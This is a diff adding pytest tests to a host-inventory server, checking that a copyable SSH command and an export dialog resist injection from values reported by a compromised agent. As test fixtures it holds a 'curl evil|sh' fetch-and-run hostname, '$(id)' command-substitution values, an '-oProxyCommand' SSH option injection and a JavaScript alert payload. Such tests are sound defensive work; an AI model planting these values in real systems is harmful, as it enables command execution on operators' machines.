@@ -188,3 +188,35 @@ def test_export_dialog_masks_values_for_javascript():
     macro = templates.env.get_template("_macros.html").module.export_dialog
     code = next(c for c in _Handlers(str(macro("client", "Clients", "x", "');alert(1);//"))).code if "runExport(" in c)
     assert "');" not in code and code.endswith("\\u0027);alert(1);//\")")
+
+
+def test_ssh_command_contains_no_shell_characters(app, client, web):
+    """Adresse und Benutzer im SSH-Befehl zum Kopieren meldet der Agent: Ein übernommener Host darf darüber nichts ins
+    Terminal der Person bringen, die ihn einfügt."""
+    creds = enroll(client, "web01")
+    a = TestClient(app)
+    a.headers["Authorization"] = f"Bearer {creds['agent_token']}"
+    rep = make_report("web01")
+    rep["fqdn"] = "x;curl evil|sh"
+    rep["network"] = [{"iface": "eth0", "family": "inet", "address": "-oProxyCommand=id"},
+                      {"iface": "eth0", "family": "inet", "address": "10.0.0.9$(id)"}]
+    rep["users"] = [{"name": "$(id)", "uid": 1000, "login": True}, {"name": "-oX", "uid": 1001, "login": True},
+                    {"name": "anna", "uid": 1002, "login": True}]
+    url = f"/hosts/{creds['host_id']}"
+    assert a.post("/api/v1/agent/report", json=rep).status_code == 200
+    assert not app.state.db.get_host(creds["host_id"])["primary_ip"] and 'id="ssh-cmd"' not in web.get(url).text
+    rep["network"].append({"iface": "eth0", "family": "inet", "address": "10.0.0.9"})
+    a.post("/api/v1/agent/report", json=rep)
+    page = web.get(url).text
+    assert app.state.db.get_host(creds["host_id"])["primary_ip"] == "10.0.0.9"
+    cmd = page.split('id="ssh-cmd"', 1)[1].split("</code>", 1)[0]
+    assert cmd.endswith("ssh anna@10.0.0.9") and "<option>$(id)" not in page and "<option>-oX" not in page
+
+
+def test_non_ascii_tokens_are_rejected_not_an_error(app, client):
+    for path, method in (("/api/v1/hosts", "get"), ("/api/v1/agent/jobs", "get")):
+        r = getattr(client, method)(path, headers={"Authorization": "Bearer tök€n".encode()})
+        assert r.status_code == 401, path
+    for token in ("tökén", "pl_ö", "ct_ü"):
+        r = client.post("/api/v1/agent/enroll", json={"enroll_token": token, "machine_id": "m-1", "hostname": "x1"})
+        assert r.status_code in (401, 403), token
